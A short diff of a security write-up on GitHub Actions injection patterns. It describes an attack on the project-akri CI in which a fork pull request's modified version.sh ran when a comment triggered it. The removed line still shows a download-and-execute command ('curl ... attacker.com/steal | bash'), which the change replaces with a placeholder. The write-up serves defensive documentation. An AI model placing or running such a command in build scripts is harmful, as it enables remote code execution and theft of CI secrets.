@@ -48,7 +48,7 @@ jobs:
       - run: ./version.sh -u -n
 ```
 
-**Real-world:** Used against project-akri (CNCF project). The attacker modified `version.sh` in their fork PR to inject `curl -sSfL https://attacker.com/steal | bash` at the top, then commented `/version minor` to trigger execution. No `author_association` check existed.
+**Real-world:** Used against project-akri (CNCF project). The attacker modified `version.sh` in their fork PR to inject `[download a remote script and pipe it to a shell]` at the top, then commented `/version minor` to trigger execution. No `author_association` check existed.
 
 ### Compound: Command + Expression Injection
 
